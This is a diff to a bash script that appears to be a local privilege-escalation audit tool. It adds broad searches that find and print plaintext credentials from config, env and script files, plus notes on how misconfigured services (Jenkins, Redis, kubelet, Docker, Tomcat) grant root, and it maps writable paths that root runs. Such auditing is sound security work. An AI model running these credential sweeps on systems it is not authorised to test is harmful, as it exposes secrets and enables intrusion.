+CODE_CRED_RE="($CRED_KEYS)[A-Za-z0-9_]*[\"']?[[:space:]]*([=:]|,|=>)[[:space:]]*[\"'][^\"'\$<{ ][^\"']{3,}[\"']|auth[[:space:]]*=[[:space:]]*\\([[:space:]]*[\"'][^\"']+[\"'][[:space:]]*,[[:space:]]*[\"'][^\"']+[\"']|[a-z][a-z0-9+.-]*://[^:/@[:space:]\"'\$]+:[^@/[:space:]\"'\$]{3,}@|(mysqli?_connect|new mysqli|new PDO|pg_connect|pymysql\.connect|psycopg2\.connect|mysql\.connector\.connect)[[:space:]]*\\([^)]*[\"'][^\"']+[\"']|passw(or)?d[[:space:]]+(is|was)[[:space:]:=]+[^[:space:]]|(zip|unzip)[^|]* -P[[:space:]]*[^[:space:]\$]{3,}|7z[^|]* -p[^[:space:]\$]{3,}|curl[^|]* (-u|--user)[[:space:]]+[^[:space:]:\$]+:[^[:space:]\$]{3,}|openssl[^|]* (-k|-pass pass:)[[:space:]]*[^[:space:]\$]{3,}|^[[:space:]]*(export[[:space:]]+)?[A-Za-z0-9_]*(PASS|PASSWORD|PASSWD|SECRET|TOKEN|APIKEY|API_KEY)[A-Za-z0-9_]*=[^\$[:space:]\"'(][^[:space:]]{3,}|--password[= ][^\$[:space:]]|(mysql|mysqldump|mariadb|sshpass)[^|]*[[:space:]]-p[\"']?[^[:space:]\$\"'-][^[:space:]]{3,}"
+# config files with real credential values. Newest first, so that the
+# caps cut off stale vendor files rather than the application's own config.
+GRP_READ=""
+if [ "$IS_ROOT" -eq 0 ]; then
+    # shellcheck disable=SC2086
+    GRP_READ=$(timeout 15 find /etc /opt /srv /var/www /usr/local /boot /var/backups /var/log /home /mnt /usr/bin /usr/sbin $EXTRA_ROOTS \
+        -xdev -maxdepth 6 -type f -readable ! -user "$ME" ! -perm -o+r ! -path '*/.cache/*' ! -path '*/node_modules/*' \
+        ! -path "$HOME/*" 2>/dev/null | head -40)
+fi
+CRED_FILES=$(
+    {
+        # shellcheck disable=SC2086
+        timeout 25 find /var/www /opt /srv /home /etc /usr/local /var/backups /mnt /root /var/lib $EXTRA_ROOTS -maxdepth 7 -type f -readable -size -600k \( \
+            -name '.env' -o -name '.env.*' -o -name '*.env' -o -name 'wp-config.php*' -o -name 'configuration.php*' \
+            -o -name 'config*.php*' -o -name 'settings.php' -o -name 'LocalSettings.php' -o -name 'db.php' \
+            -o -name 'database.*' -o -name 'settings.py' -o -name 'local_settings.py' -o -name 'appsettings*.json' \
+            -o -name 'application*.properties' -o -name 'application*.yml' -o -name '.my.cnf' -o -name '*.cnf' \
+            -o -name '.pgpass' -o -name '.netrc' -o -name '.git-credentials' -o -name 'credentials' \
+            -o -name 'credentials.*' -o -name 'secrets.*' -o -name '.htpasswd' -o -name 'tomcat-users.xml' \
+            -o -name 'docker-compose*.yml' -o -name '.npmrc' -o -name '.pypirc' -o -name '*.cfg' -o -name '*.ini' \
+            -o -name '.env*' -o -name '*.properties' -o -name '*.conf.php' -o -name '*conf*.php' -o -name 'application*.yaml' \
+            -o -name 'hibernate.cfg.xml' -o -name 'context.xml' -o -name 'server.xml' -o -name 'persistence.xml' \
+            -o -name 'db.json' -o -name 'config.py' -o -name 'config.json' -o -name 'config.yml' -o -name 'config.yaml' \
+            -o -name 'config.inc' -o -name 'settings.json' -o -name 'secrets' -o -name '*.secret' -o -name 'wp-config*' \
+            -o -name 'snmpd.conf' -o -name 'snmp.conf' -o -name 'config' -o -name '*.rc' -o -name 'rsyncd.secrets' -o -name 'rsyncd.conf' \
+            -o -name 'smb.conf' -o -name 'ftpusers' -o -name 'vsftpd*.conf' -o -name 'proftpd.conf' -o -name 'pg_hba.conf' \
+            -o -name 'redis.conf' -o -name 'mongod.conf' -o -name 'my.cnf' -o -name 'debian.cnf' -o -name '*.pgpass' -o -name 'auth.json' \) \
+            ! -path '/var/lib/dpkg/*' ! -path '/var/lib/apt/*' ! -path '/var/lib/snapd/*' ! -path '/var/lib/systemd/*' \
+            ! -path '*/node_modules/*' ! -path '/etc/ssl/*' ! -path '/etc/alternatives/*' ! -path '*/.git/objects/*' \
+            ! -path '*/site-packages/*' ! -path '*/dist-packages/*' ! -path '/usr/local/lib/scan/*' \
+            ! -path '*/third_party/*' ! -path '*/vendor/*' ! -path '*/testdata/*' ! -path '*/tests/*' \
+            ! -name '*.py' ! -name '*.js' ! -name '*.ts' ! -name '*.go' ! -name '*.rb' ! -name '*.java' \
+            ! -name '*.c' ! -name '*.h' ! -name '*.md' ! -name '*.html' ! -name '*.rst' \
+            -printf '%T@ %p\n' 2>/dev/null
+        # application and maintenance code outside the system directories
+        # shellcheck disable=SC2086
+        timeout 20 find /var/www /opt /srv /usr/local/bin /usr/local/sbin /usr/local/etc /etc/default /etc/cron.d /etc/cron.daily $EXTRA_ROOTS \
+            -maxdepth 7 -type f -readable -size -200k \( -name '*.conf' -o -name '*.yml' -o -name '*.yaml' -o -name '*.json' \
+            -o -name '*.xml' -o -name '*.sh' -o -name '*.py' -o -name '*.pl' -o -name '*.php' -o -name '*.rb' \
+            -o -name '*.properties' -o -name '*.txt' -o ! -name '*.*' \) \
+            ! -path '*/node_modules/*' ! -path '*/site-packages/*' ! -path '*/dist-packages/*' ! -path '*/.git/*' \
+            ! -path '*/vendor/*' ! -path '/usr/local/lib/scan/*' -newer /etc/hostname \
+            -printf '%T@ %p\n' 2>/dev/null
+        # /etc files changed after the system was installed are the admin's own
+        timeout 15 find /etc -maxdepth 4 -type f -readable -size -200k -newer /etc/os-release \
+            ! -path '/etc/ssl/*' ! -path '/etc/alternatives/*' ! -path '/etc/ca-certificates/*' ! -name '*.pem' ! -name '*.crt' \
+            ! -name 'ld.so.cache' ! -name 'passwd*' ! -name 'group*' ! -name 'shadow*' ! -name 'gshadow*' ! -name 'subuid*' ! -name 'subgid*' \
+            ! -name 'mtab' ! -name 'machine-id' ! -name 'hostname' ! -name 'hosts' ! -name 'resolv.conf' ! -name 'fstab' ! -name 'nsswitch.conf' \
+            ! -path '/etc/pam.d/*' ! -path '/etc/sudoers*' ! -path '/etc/apt/*' ! -path '/etc/systemd/*' ! -path '/etc/polkit-1/*' \
+            -printf '%T@ %p\n' 2>/dev/null | sort -rn | head -150
+        # scripts and configs named on the command lines of running services
+        ps -eo args= 2>/dev/null | tr ' =' '\n\n' | grep '^/' | sort -u | while IFS= read -r pa; do
+            case "$pa" in /usr/bin/*|/usr/sbin/*|/bin/*|/sbin/*|/usr/lib/*|/lib/*|/proc/*|/dev/*|/usr/local/lib/scan/*) continue ;; esac
+            [ -f "$pa" ] && [ -r "$pa" ] && [ "$(stat -c %s "$pa" 2>/dev/null || echo 9999999)" -lt 300000 ] && printf '9999999998 %s\n' "$pa"
+        done
+        # files kept from the public but readable by you come first
+        printf '%s\n' "$GRP_READ" | while IFS= read -r gf; do
+            [ -n "$gf" ] && [ "$(stat -c %s "$gf" 2>/dev/null || echo 9999999)" -lt 600000 ] && printf '9999999999 %s\n' "$gf"
+        done
+        # files that root units load as environment
+        # shellcheck disable=SC2046
+        for ef in $(grep -rhsiE '^[[:space:]]*EnvironmentFile[[:space:]]*=' /etc/systemd/system /usr/lib/systemd/system 2>/dev/null \
+            | cut -d= -f2- | sed 's/^[[:space:]]*-*//' | sort -u); do
+            [ -f "$ef" ] && [ -r "$ef" ] && printf '9999999999 %s\n' "$ef"
+        done
+    } | sort -rn | cut -d' ' -f2- | awk '!seen[$0]++' | head -400)
+
+# Configuration of well-known products: where each keeps its credentials
+# and the settings that turn it into a way up. Reported per file, with the
+# lines that matter, instead of leaving them to the generic search.
+PROD_SEEN=" "
+prod_cfg() {   # FILE PRODUCT LINE-REGEX WHY
+    local f="$1" prod="$2" re="$3" why="$4" lines sev=MED
+    [ -f "$f" ] && [ -r "$f" ] && [ -s "$f" ] || return
+    case "$PROD_SEEN" in *" $f "*) return ;; esac
+    lines=$(grep -naiE "$re" "$f" 2>/dev/null | grep -avE '^[0-9]+:[[:space:]]*(#|//|;|\*)' | head -8 | cut -c1-170)
+    [ -n "$lines" ] || return
+    PROD_SEEN="${PROD_SEEN}$f "
+    printf '%s\n' "$lines" | grep -qiE 'pass|secret|token|psk|bindpw|authtok|community|anonymous|AlwaysAllow|exec|trust|skip-grant|private|hvs\.|s\.[A-Za-z0-9]{20}' && sev=HIGH
+    add_finding "$sev" "$prod configuration you can read: $f" \
+        "$(ls -l "$f" 2>/dev/null | awk '{print $1, $3":"$4}')
+$(printf '%s\n' "$lines" | sed 's/^/  /')
+$why
+$(reuse_hint)" "cat $f"
+}
+if [ "$IS_ROOT" -eq 0 ]; then
+    for f in /etc/passbolt/passbolt.php /var/www/*/config/passbolt.php /var/www/passbolt/config/passbolt.php; do
+        prod_cfg "$f" "Passbolt" "'(username|password|database|host)'[[:space:]]*=>|fingerprint|private|public" \
+            "Passbolt's database login, and the path of the server GPG key. The database holds every user's encrypted secrets."
+    done
+    for f in /var/www/*/include/config.php /var/www/*/*/include/config.php /usr/share/cacti/site/include/config.php /etc/cacti/debian.php; do
+        prod_cfg "$f" "Cacti" '\$database_(username|password|default|hostname)|\$(dbuser|dbpass|dbname)' "Cacti's database login. The user table in that database holds the web logins."
+    done
+    for f in /var/www/*/sites/default/settings.php /var/www/*/*/sites/default/settings.php /var/www/sites/default/settings.php; do
+        prod_cfg "$f" "Drupal" "'(database|username|password|host)'[[:space:]]*=>|hash_salt|^\\\$db_url" "Drupal's database login. The users table holds the site password hashes."
+    done
+    for f in /var/www/*/configuration.php /var/www/*/*/configuration.php; do
+        prod_cfg "$f" "Joomla" 'public \$(user|password|db|host|secret|smtppass)' "Joomla's database login and secret."
+    done
+    for f in /var/www/*/LocalSettings.php /var/www/*/*/LocalSettings.php /etc/mediawiki/LocalSettings.php; do
+        prod_cfg "$f" "MediaWiki" '\$wg(DBuser|DBpassword|DBname|DBserver|SecretKey|UpgradeKey)' "MediaWiki's database login and secret keys."
+    done
+    for f in /etc/mosquitto/mosquitto.conf /etc/mosquitto/conf.d/*.conf; do
+        prod_cfg "$f" "Mosquitto (MQTT)" '^[[:space:]]*(allow_anonymous|password_file|acl_file|listener|user|bind_address)' \
+            "allow_anonymous true means anyone local can subscribe to every topic (#) and publish. Messages on a broker often carry credentials, keys or commands for the service that listens."
+    done
+    for f in /etc/logstash/startup.options /etc/default/logstash; do
+        prod_cfg "$f" "Logstash" '^[[:space:]]*(LS_USER|LS_GROUP)' "The account Logstash runs as. As root, every pipeline action is a root action."
+    done
+    for f in /etc/logstash/conf.d/*.conf /etc/logstash/*.conf; do
+        prod_cfg "$f" "Logstash pipeline" 'exec[[:space:]]*\{|command[[:space:]]*=>|path[[:space:]]*=>|match[[:space:]]*=>|password|codec' \
+            "An exec output or filter runs a command built from the event. If the input 'path =>' is a place you can write, a file whose content matches the pattern is a command run as the Logstash account."
+    done
+    for f in /var/lib/kubelet/config.yaml /etc/kubernetes/kubelet.conf /etc/kubernetes/kubelet/kubelet-config.json; do
+        prod_cfg "$f" "kubelet" 'anonymous|enabled:|mode:|readOnlyPort|authentication|authorization|webhook' \
+            "anonymous enabled with authorization mode AlwaysAllow means the kubelet API (port 10250) lists pods and runs commands in them without credentials."
+    done
+    for f in "$HOME/.vault-token" /home/*/.vault-token /root/.vault-token; do
+        prod_cfg "$f" "HashiCorp Vault token" '.' "A Vault login token. With VAULT_ADDR it reads secrets, and can issue SSH one-time passwords or certificates if such a role exists (vault secrets list, vault read ssh/roles/...)."
+    done
+    for f in /etc/openmediavault/config.xml; do
+        prod_cfg "$f" "OpenMediaVault" '<(password|username|name|sshpubkey|sshcertificate)>' "OpenMediaVault's central config. Members of its config group can change it, and omv-salt / omv-rpc apply it as root."
+    done
+    for f in /etc/mongod.conf /etc/mongodb.conf; do
+        prod_cfg "$f" "MongoDB" 'authorization|^[[:space:]]*auth[[:space:]]*=|bindIp|bind_ip|port' "Without an uncommented 'authorization: enabled' (or auth = true) the database needs no login."
+    done
+    for f in /etc/redis/redis.conf /etc/redis.conf /etc/redis/*.conf; do
+        prod_cfg "$f" "Redis" '^[[:space:]]*(requirepass|protected-mode|bind|dir|dbfilename|unixsocket|unixsocketperm|rename-command|masterauth)' \
+            "requirepass is the password if set. Redis can write a file named dbfilename into dir as the account it runs as."
+    done
+    for f in /etc/rsyncd.conf; do
+        prod_cfg "$f" "rsync daemon" '^[[:space:]]*(\[|uid|gid|read only|path|auth users|secrets file|hosts allow)' "A module with 'read only = no' and uid = root writes files as root into its path."
+    done
+    for f in /etc/tomcat*/tomcat-users.xml /opt/tomcat*/conf/tomcat-users.xml /usr/share/tomcat*/conf/tomcat-users.xml /var/lib/tomcat*/conf/tomcat-users.xml /usr/local/tomcat/conf/tomcat-users.xml; do
+        prod_cfg "$f" "Tomcat users" 'username=|password=|roles=' "Tomcat manager logins. A manager-script or manager-gui role can deploy code as the Tomcat account."
+    done
+    for f in /etc/grafana/grafana.ini; do
+        prod_cfg "$f" "Grafana" '^[[:space:]]*(admin_user|admin_password|secret_key|password|url|type|path)[[:space:]]*=' "Grafana admin login and database location (grafana.db holds user hashes and data-source passwords)."
+    done
+    for f in /etc/zabbix/zabbix_server.conf /etc/zabbix/web/zabbix.conf.php /etc/zabbix/zabbix_agentd.conf; do
+        prod_cfg "$f" "Zabbix" 'DBPassword|DBUser|DBName|\$DB\[|EnableRemoteCommands|AllowKey|UserParameter|AllowRoot' "Zabbix database login. AllowRoot=1 with remote commands or UserParameter means commands run as root."
+    done
+    for f in /etc/phpmyadmin/config-db.php /etc/phpmyadmin/config.inc.php; do
+        prod_cfg "$f" "phpMyAdmin" 'dbpass|dbuser|controlpass|controluser|blowfish_secret' "phpMyAdmin's control user for the database server."
+    done
+    for f in /etc/postfix/sasl_passwd /etc/exim4/passwd.client /etc/msmtprc /etc/ssmtp/ssmtp.conf /etc/mail.rc; do
+        prod_cfg "$f" "Mail relay" 'pass|auth|user|login|^[^#[:space:]]+[[:space:]]*:[^:]+:' "Login for the outgoing mail relay, often a real mailbox or domain account."
+    done
+    for f in /etc/nslcd.conf /etc/ldap.conf /etc/ldap/ldap.conf /etc/pam_ldap.conf /etc/sssd/sssd.conf /etc/openldap/ldap.conf; do
+        prod_cfg "$f" "LDAP client" 'bindpw|bindpasswd|binddn|rootbinddn|ldap_default_authtok|ldap_default_bind_dn|^[[:space:]]*(uri|base)[[:space:]]' "The directory bind account. It can usually read every user, and is often a reused or privileged account."
+    done
+    for f in /etc/ipsec.secrets /etc/swanctl/swanctl.conf /etc/strongswan/ipsec.secrets /etc/racoon/psk.txt; do
+        prod_cfg "$f" "IPsec" 'PSK|secret|RSA|EAP|XAUTH|^[^#]' "VPN pre-shared keys and logins."
+    done
+    for f in /etc/NetworkManager/system-connections/* /etc/wpa_supplicant/*.conf /etc/wpa_supplicant.conf; do
+        prod_cfg "$f" "Network connection" 'psk=|password=|identity=|ssid=|wep-key' "Saved Wi-Fi/VPN credentials."
+    done
+    for f in /etc/openvpn/*.conf /etc/openvpn/*/*.conf /etc/openvpn/*.txt /etc/openvpn/auth*; do
+        prod_cfg "$f" "OpenVPN" 'auth-user-pass|askpass|^[[:space:]]*(key|secret|remote|up|down|script-security)[[:space:]]|^[^#[:space:]]+$' "VPN credentials and key paths. 'up'/'down' scripts run as root."
+    done
+    for f in /etc/ansible/hosts /etc/ansible/ansible.cfg "$HOME/.ansible.cfg" /etc/ansible/group_vars/* /etc/ansible/host_vars/*; do
+        prod_cfg "$f" "Ansible" 'ansible_(ssh_|become_)?pass|ansible_user|ansible_become|vault_password_file|become_|remote_user' "Ansible inventory logins: accounts on this and other machines, often with become=root."
+    done
+    for f in /etc/docker/daemon.json; do
+        prod_cfg "$f" "Docker daemon" 'hosts|tcp://|userns|insecure|group' "A tcp:// host without TLS is the Docker API open to whoever can reach it; 'group' is who may use the socket."
+    done
+    for f in /etc/postgresql/*/main/pg_hba.conf /var/lib/pgsql/data/pg_hba.conf /var/lib/postgresql/data/pg_hba.conf; do
+        prod_cfg "$f" "PostgreSQL access rules" '^[[:space:]]*(local|host)[a-z]*[[:space:]].*trust' "'trust' lets the listed clients log in as any database user, the postgres superuser included, without a password."
+    done
+    for f in /etc/mysql/debian.cnf /etc/mysql/my.cnf /etc/mysql/conf.d/*.cnf /etc/mysql/mysql.conf.d/*.cnf /etc/mysql/mariadb.conf.d/*.cnf /etc/my.cnf; do
+        prod_cfg "$f" "MySQL/MariaDB" 'skip-grant-tables|secure_file_priv|plugin_dir|^[[:space:]]*(user|password)[[:space:]]*=' "skip-grant-tables means no logins are checked. user = root for the server, an empty secure_file_priv and a writable plugin_dir let database users read, write and load code as root."
+    done
+    for f in /etc/samba/smb.conf; do
+        prod_cfg "$f" "Samba" '^[[:space:]]*(\[|guest ok|writable|writeable|write list|path|force user|valid users|read only)' "Shares with their paths and who may write. 'force user = root' on a writable share writes as root."
+    done
+    for f in /etc/vsftpd.conf /etc/vsftpd/vsftpd.conf /etc/proftpd/proftpd.conf; do
+        prod_cfg "$f" "FTP server" '^[[:space:]]*(anonymous_enable|write_enable|anon_upload_enable|anon_mkdir_write_enable|local_enable|chroot_local_user|anon_root|local_root)' "Anonymous or local write access and where it lands."
+    done
+    for f in /var/lib/jenkins/secrets/initialAdminPassword /var/lib/jenkins/credentials.xml /var/lib/jenkins/config.xml /var/jenkins_home/credentials.xml; do
+        prod_cfg "$f" "Jenkins" 'password|secret|privateKey|username|passphrase|^[0-9a-f]{32}$|useSecurity|authorizationStrategy' "Jenkins stores credentials encrypted with master.key and hudson.util.Secret in the same home; with both they decrypt offline."
+    done
+    for f in /etc/gitlab/gitlab.rb /etc/gitlab/gitlab-secrets.json /etc/gitea/app.ini /etc/gogs/app.ini /var/lib/gitea/custom/conf/app.ini; do
+        prod_cfg "$f" "Git server" 'password|PASSWD|SECRET_KEY|INTERNAL_TOKEN|JWT_SECRET|smtp_|initial_root|^(PATH|HOST|NAME|USER)[[:space:]]*=' "The git server's database login and signing secrets."
+    done
+    for f in /etc/crypttab; do
+        prod_cfg "$f" "Disk encryption (crypttab)" 'keyscript|/[A-Za-z]' "Key files and keyscripts for encrypted volumes. The same material is packed into the initrd in /boot."
+    done
+    # compose files: what the containers get from the host
+    while IFS= read -r f; do
+        prod_cfg "$f" "docker-compose" 'docker\.sock|privileged:|-[[:space:]]*/:/|-[[:space:]]*/(etc|root|home)[:/]|PUID=0|user:[[:space:]]*"?(root|0)|network_mode:[[:space:]]*"?host|pid:[[:space:]]*"?host|cap_add|PASSWORD|SECRET|_KEY|TOKEN' \
+            "A container that gets the docker socket, the host root, or 'privileged' is root on the host for whoever controls that container."
+    done < <(timeout 10 find /opt /srv /home /var/www /root /etc /usr/local $EXTRA_ROOTS -maxdepth 5 -xdev -type f -readable \
+        \( -name 'docker-compose*.yml' -o -name 'docker-compose*.yaml' -o -name 'compose.yml' -o -name 'compose.yaml' \) 2>/dev/null | head -6)
+fi
+
+CRED_N=0
+CRED_MORE=""
 while IFS= read -r envfile; do
     [ -n "$envfile" ] || continue
-    HITS=$(grep -inE "$CRED_RE" "$envfile" 2>/dev/null | grep -vEi "$NOISE_RE" | head -4)
+    case "$PROD_SEEN" in *" $envfile "*) continue ;; esac
+    grep -Iq . "$envfile" 2>/dev/null || continue
+    case "$envfile" in
+        *.py|*.sh|*.pl|*.rb|*.js|*.php|*.bash|*.go|*.java|*.ts|*.erl|*.escript) cre="$CODE_CRED_RE" ;;
+        *.*) cre="$CRED_RE" ;;
+        *) cre="$CODE_CRED_RE" ;;
+    esac
+    case "$envfile" in *wp-config*|*config*.php*|*conf*.php|*settings.php|*.env|*.env.*|*/.env*|*.inc) cre="$CRED_RE" ;; esac
+    HITS=$(grep -inE "$cre" "$envfile" 2>/dev/null | grep -vEi "$NOISE_RE" | head -4 | cut -c1-180)
     [ -n "$HITS" ] || continue
-    add_finding HIGH "Credentials in $envfile" "$(echo "$HITS" | sed 's/^/  /')" \
+    if [ "$CRED_N" -ge 12 ]; then
+        CRED_MORE="${CRED_MORE}${envfile}
+"
+        continue
+    fi
+    CRED_N=$((CRED_N + 1))
+    CTX=$(grep -inE "(user(name)?|login|db_?user|db_?name|db_?host|host(name)?|server|account)[\"']?[[:space:]]*([=:]|,|=>)" "$envfile" 2>/dev/null \
+        | grep -vEi "$NOISE_RE" | head -4 | cut -c1-150)
+    CTX_ACC=$(for lu in $LOGIN_USERS $ME; do grep -qw -- "$lu" "$envfile" 2>/dev/null && printf '%s ' "$lu"; done)
+    add_finding HIGH "Credentials in $envfile" "$(echo "$HITS" | sed 's/^/  /')${CTX:+
+with, in the same file:
+$(printf '%s\n' "$CTX" | sed 's/^/  /')}${CTX_ACC:+
+local accounts named in this file: $CTX_ACC}
+$(ls -l "$envfile" 2>/dev/null | awk '{print $1, $3":"$4}')
+$(reuse_hint)" \
         "cat $envfile"
-done < <(find /var/www /opt /srv /home /etc -maxdepth 4 \( \
-    -name '.env' -o -name 'wp-config.php' -o -name 'configuration.php' \
-    -o -name 'config.php' -o -name 'db.php' -o -name 'database.yml' \
-    -o -name 'settings.py' -o -name 'appsettings.json' -o -name 'application.properties' \
-    -o -name '*.cfg' -o -name '*.ini' \) -readable -type f 2>/dev/null | head -60)
+done <<< "$CRED_FILES"
+[ -n "$CRED_MORE" ] && add_finding MED "More files that look like they hold credentials" \
+    "$(printf '%s' "$CRED_MORE" | cap_list 15)" "grep -inE 'passw|secret|token|key' $(printf '%s' "$CRED_MORE" | head -1)"
 
 # cloud.cfg ships a NOPASSWD sudo template for its default user. That is only
 # a real finding if the user it names actually exists on this box.
@@ -3172,11 +3891,1695 @@ if [ -r /var/lib/cloud/instance/user-data.txt ] && [ -s /var/lib/cloud/instance/
         "cat /var/lib/cloud/instance/user-data.txt"
 fi
 
+ps_snap
+# =================== WHAT ROOT RUNS, AND WHAT IT TOUCHES ===========
+# A root job is only as safe as every file it runs, sources or works on.
+# Collect what root executes (level 1), then read the scripts among those
+# for the files and directories they use in turn (level 2 and 3), and test
+# each path for write access, including replace-by-rename. Read-only.
+UNIT_DIRS="/etc/systemd/system /run/systemd/system /usr/lib/systemd/system /usr/local/lib/systemd/system"
+[ -L /lib ] || UNIT_DIRS="$UNIT_DIRS /lib/systemd/system"
+
+unit_is_root() {
+    local u
+    u=$(grep -ihE '^[[:space:]]*User[[:space:]]*=' "$1" 2>/dev/null | tail -1 | cut -d= -f2- | tr -d '[:space:]')
+    [ -z "$u" ] || [ "$u" = root ] || [ "$u" = 0 ]
+}
+
+# Sources most likely to be custom come first, so they are followed before any cap.
+l1_priority() {
+    # what root is running right now
+    ps_snap
+    printf '%s\n' "$PS_SNAPS" | awk '$1=="root" || $1=="0" { $1=""; print }' \
+        | grep -vE '^ *\[|gtfo-check|ps -eo|^ *(sudo|su|runuser|setpriv|gosu|sshd:)( |$)' | grep -vF -- "$SELF_NAME" \
+        | awk '{ if (length($0) > 300) { $0 = substr($0, 1, 300); sub(/ [^ ]*$/, "") } print }' | sort -u \
+        | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\trunning root process:" $2}'
+
+    # commands sudo lets you run
+    if [ -n "$SUDO_OUTPUT" ]; then
+        printf '%s\n' "$SUDO_OUTPUT" | grep -E '^[[:space:]]+\(' | sed -E 's#(-[A-Za-z]|=)/# /#g' | awk "$ABS_AWK" \
+            | awk -F'\t' '{gsub(/^[ \t]+/, "", $2); print $1 "\tc\tsudo rule: " $2}'
+    fi
+}
+
+# Emits "PATH<TAB>KIND<TAB>SOURCE"; KIND x = executed, c = decide by looks,
+# f = configuration file (checked for write access, not followed)
+l1_targets() {
+    local nonroot f d line
+    # systemd units that run as root: Exec* commands and EnvironmentFile
+    # shellcheck disable=SC2086
+    nonroot=$(grep -rlsiE '^[[:space:]]*User[[:space:]]*=' $UNIT_DIRS 2>/dev/null | while IFS= read -r f; do
+        unit_is_root "$f" || printf '%s:\n' "$f"; done)
+    # shellcheck disable=SC2086
+    grep -rHsiE '^[[:space:]]*(Exec[A-Za-z]+|EnvironmentFile|Path[A-Za-z]+|DirectoryNotEmpty)[[:space:]]*=' $UNIT_DIRS 2>/dev/null \
+        | { if [ -n "$nonroot" ]; then grep -vF -- "$nonroot"; else cat; fi; } \
+        | awk '{
+            i = index($0, ":"); f = substr($0, 1, i - 1); rest = substr($0, i + 1)
+            j = index(rest, "="); key = rest; sub(/=.*/, "", key); gsub(/[ \t]/, "", key)
+            v = substr(rest, j + 1); gsub(/["\047;=]/, " ", v); n = split(v, a, /[ \t]+/); first = 1
+            for (k = 1; k <= n; k++) {
+                t = a[k]; sub(/^[-+!@:|]+/, "", t)
+                if (t == "") continue
+                if (t ~ /^\//) print t "\t" (key ~ /^(Path|Directory)/ ? "c" : (first || key ~ /^Environment/ ? "x" : "c")) "\tsystemd unit " f " (" key ")"
+                first = 0
+            }
+        }'
+
+    # crontabs: every path on every job line
+    for f in /etc/crontab /etc/anacrontab /etc/cron.d/* /var/spool/cron/crontabs/* /var/spool/cron/root; do
+        [ -f "$f" ] && [ -r "$f" ] || continue
+        grep -vE "$CRON_LINE_RE" "$f" 2>/dev/null | awk "$ABS_AWK" \
+            | awk -F'\t' -v f="$f" '{print $1 "\tc\tcron job in " f ": " $2}'
+    done
+
+    # scripts root runs because of where they are
+    for d in /etc/cron.hourly /etc/cron.daily /etc/cron.weekly /etc/cron.monthly /etc/update-motd.d \
+        /etc/profile.d /etc/NetworkManager/dispatcher.d /etc/network/if-up.d /etc/network/if-pre-up.d \
+        /etc/network/if-down.d /etc/ppp/ip-up.d /etc/init.d; do
+        [ -d "$d" ] || continue
+        for f in "$d"/*; do
+            [ -f "$f" ] && printf '%s\tx\troot runs every file in %s\n' "$f" "$d"
+        done
+    done
+    # configuration root reads: writable = root's behaviour is yours to set
+    for d in /etc/apt/apt.conf.d /etc/logrotate.d /etc/pam.d /etc/udev/rules.d /etc/ld.so.conf.d \
+        /etc/polkit-1/rules.d /etc/dbus-1/system.d /etc/ssh/sshd_config.d /etc/doas.d /etc/modprobe.d \
+        /etc/sysctl.d /etc/security/limits.d /etc/xinetd.d /etc/exports.d; do
+        [ -d "$d" ] || continue
+        for f in "$d"/*; do
+            [ -f "$f" ] && printf '%s\tf\tconfiguration root reads from %s\n' "$f" "$d"
+        done
+    done
+    for f in /etc/rc.local /etc/profile /etc/bash.bashrc /etc/zsh/zshenv /etc/zsh/zshrc /etc/environment \
+        /etc/ssh/sshd_config /etc/logrotate.conf /etc/ld.so.conf /etc/ld.so.preload /etc/doas.conf \
+        /etc/inittab /etc/exports /etc/fstab /etc/login.defs /etc/security/pam_env.conf /etc/aliases \
+        /root/.bashrc /root/.profile /root/.bash_profile /root/.ssh/authorized_keys; do
+        fk=f
+        case "$f" in /etc/rc.local|/etc/profile|/etc/bash.bashrc|/etc/zsh/*|/root/.bashrc|/root/.profile|/root/.bash_profile) fk=x ;; esac
+        { [ -e "$f" ] || [ "$f" = /root/.ssh/authorized_keys ]; } && printf '%s\t%s\tread or run by root (%s)\n' "$f" "$fk" "$f"
+    done
+
+    # commands named inside configuration that root acts on
+    {
+        # logrotate script blocks
+        cat /etc/logrotate.conf /etc/logrotate.d/* 2>/dev/null \
+            | awk '/^[ \t]*(pre|post)rotate|^[ \t]*(first|last)action|^[ \t]*preremove/ {s=1; next} /endscript/ {s=0} s' \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tlogrotate script block: " $2}'
+        # apt hooks
+        grep -hsE 'Invoke|Pre-Install-Pkgs|Post-Install' /etc/apt/apt.conf /etc/apt/apt.conf.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tapt hook: " $2}'
+        # udev RUN programs
+        grep -hsE 'RUN(\+|)=|PROGRAM=' /etc/udev/rules.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tudev rule: " $2}'
+        # D-Bus system-activated services
+        grep -hsE '^[[:space:]]*Exec[[:space:]]*=' /usr/share/dbus-1/system-services/* /etc/dbus-1/system-services/* \
+            /usr/local/share/dbus-1/system-services/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tD-Bus system service: " $2}'
+        # sshd helper programs
+        grep -hsiE '^[[:space:]]*(AuthorizedKeysCommand|AuthorizedPrincipalsCommand|ForceCommand|Subsystem)[[:space:]]' \
+            /etc/ssh/sshd_config /etc/ssh/sshd_config.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tsshd_config: " $2}'
+        # PAM helper programs and lists
+        grep -hsE 'pam_exec\.so|pam_listfile\.so|pam_script' /etc/pam.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tPAM: " $2}'
+        # inittab / xinetd servers
+        grep -hsE 'server[[:space:]]*=' /etc/xinetd.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\txinetd service: " $2}'
+        # programs the SNMP daemon runs on request
+        grep -hsE '^[[:space:]]*(extend|exec|pass|pass_persist|sh)[[:space:]]' /etc/snmp/snmpd.conf /etc/snmp/snmpd.conf.d/* 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tsnmpd runs this on an SNMP query (as the snmpd account, often root): " $2}'
+        # mail alias pipes
+        grep -hsE '\|[[:space:]]*"?/' /etc/aliases /etc/mail/aliases /etc/postfix/aliases 2>/dev/null \
+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tmail alias pipe (runs as the mail delivery user): " $2}'
+        # at jobs, when readable
+        cat /var/spool/cron/atjobs/* /var/spool/at/* 2>/dev/null | grep -vE '^[A-Za-z_]+=|^(umask|cd|export)' \
